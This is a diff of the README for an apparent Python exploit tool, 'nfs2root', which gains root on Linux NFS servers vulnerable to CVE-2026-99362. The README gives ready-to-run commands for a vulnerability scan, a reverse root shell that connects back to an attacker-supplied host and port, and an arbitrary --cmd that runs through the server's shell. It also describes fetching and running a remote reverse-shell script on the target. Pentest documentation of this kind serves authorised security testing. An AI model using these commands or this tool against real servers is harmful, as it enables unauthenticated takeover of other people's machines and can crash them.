@@ -3,27 +3,41 @@
 *NFS root exploit / privilege escalation proof-of-concept (PoC) — Python 3, no
 dependencies, Linux, offsec / pentest lab use.*
 
+`Python 3` · `no dependencies` · `Linux` · `tested on Debian 11`
+
 A demonstration tool that takes **root** on a Linux file server vulnerable to
 the NFS bug **CVE-2026-99362**, with no account and no password.
 
-> Use it only on machines you are authorized to test.
+> [!WARNING]
+> Authorized testing only. Exploitation can crash the target server: use a test
+> machine, not production.
 
-## What it does
+## Quick start
 
-- connects to the server's NFS service (port 2049);
-- exploits the bug to run a command as root;
-- gives you either an **interactive root shell** or a simple **proof file**
-  (`uid=0`);
-- in `scan` mode, only checks whether the server is vulnerable, without
-  attempting to get root.
+```sh
+git clone https://github.com/Anhydrite/nfs2root && cd nfs2root
+chmod +x nfs2root.py
 
-Tested on Debian 11. It takes a few seconds to a minute.
+./nfs2root.py <server> scan                                  # vulnerable?
+./nfs2root.py <server> --shell-host <your-ip> --shell-port 4444   # root shell
+```
 
-## Run it
+```
+EXPLOIT COMPLETE
+ROOT
+uid=0(root) ...
+```
 
-Requirements: Python 3 on your machine, the server's port 2049 reachable, and
-an exported NFS directory (default `/srv/nfs/shared`). The default path writes
-to it; see "read-only export" below if you cannot.
+A run takes a few seconds to a minute.
+
+## Install
+
+- Python 3 on your machine (standard library only — nothing to `pip install`);
+- the server's **port 2049** reachable;
+- an NFS export on the server, default `/srv/nfs/shared`. The default path
+  writes into it; see [read-only export](#troubleshooting) if it is read-only.
+
+## Usage
 
 ### Interactive root shell
 
@@ -41,7 +55,7 @@ target can reach. The shell opens directly in your terminal: you do not need
 ./nfs2root.py <server>
 ```
 
-Prints a large `EXPLOIT COMPLETE / ROOT` banner with `uid=0(root)`.
+Prints the `EXPLOIT COMPLETE / ROOT` banner with `uid=0(root)`.
 
 ### Check whether the server is vulnerable
 
@@ -49,17 +63,42 @@ Prints a large `EXPLOIT COMPLETE / ROOT` banner with `uid=0(root)`.
 ./nfs2root.py <server> scan
 ```
 
-### If the server exports a different directory
+Only checks the server without attempting to get root. Always start here.
+
+### A different export directory
 
 ```sh
 ./nfs2root.py <server> --export /path/on/the/server
 ```
 
-This is the path as the server sees it (for example `/export/nfs`), not where
-you mounted it locally. The tool drops its helper there and reads the proof
-back from the same place.
+This is the path **as the server sees it** (for example `/export/nfs`), not
+where you mounted it locally. The tool drops its helper there and reads the
+proof back from the same place.
 
-### If the export is read-only
+## Options
+
+| Option | Default | Effect |
+| --- | --- | --- |
+| `--shell-host IP` | — | address the target connects back to (interactive shell) |
+| `--shell-port N` | — | port the shell opens on; the tool listens, you start nothing |
+| `--export DIR` | `/srv/nfs/shared` | export path as seen by the server |
+| `--cmd 'SH'` | — | command run by the server's `/bin/sh -c` (27 chars max) |
+| `--verbose` | off | show the details of each step |
+| `--help` | — | the few useful options, plus advanced tuning flags |
+
+Advanced users have tuning options (sessions, spray, retries, timeouts, JSONL
+output); `--help` lists them.
+
+## Troubleshooting
+
+If something is wrong, the tool says so clearly and stops.
+
+### The run ends as `FAILED`
+
+A custom `--cmd` that does not write `<dir>/p` ends the run as `FAILED` even
+though the command ran. Judge it by its effect, not by the exit banner.
+
+### The export is read-only
 
 Nothing has to be written to it: the forged request runs the server's own
 `/bin/sh -c <cmd>`, and `--cmd` sets that command (27 characters max):
@@ -78,25 +117,22 @@ Adapt the path; `--cmd` is limited to 27 characters.
 
 `x` is a script on your machine, served over HTTP, and can contain the full
 reverse shell (hardcode the callback address in it). If a script is already
-readable on the export, `--cmd 'sh /path/on/server/x'` also works. A custom
-command that does not write `<dir>/p` ends the run as `FAILED` even though it
-ran; judge it by its effect.
+readable on the export, `--cmd 'sh /path/on/server/x'` also works.
 
-`--help` lists the few useful options; `--verbose` shows the details.
+## How it works
 
-## Result
+1. connect to the server's NFS service (port 2049);
+2. exploit the bug to run a command as root on the server;
+3. read back an `uid=0` proof file, or hand you an interactive root shell.
 
-A successful run looks like this:
+In `scan` mode, step 2 only checks whether the server is vulnerable.
 
-```
-EXPLOIT COMPLETE
-ROOT
-uid=0(root) ...
-```
+## Tested on
 
-If it fails, the tool says so clearly and stops.
+Debian 11. Other distributions sharing the vulnerable NFS stack are expected to
+work; report what you see.
 
-## Warning
+## Legal
 
-Authorized testing only. Exploitation can crash the target server: use a test
-machine, not production.
+Authorized testing only. Use it on machines you own or have written permission
+to test. Exploitation can crash the target: never run it against production.
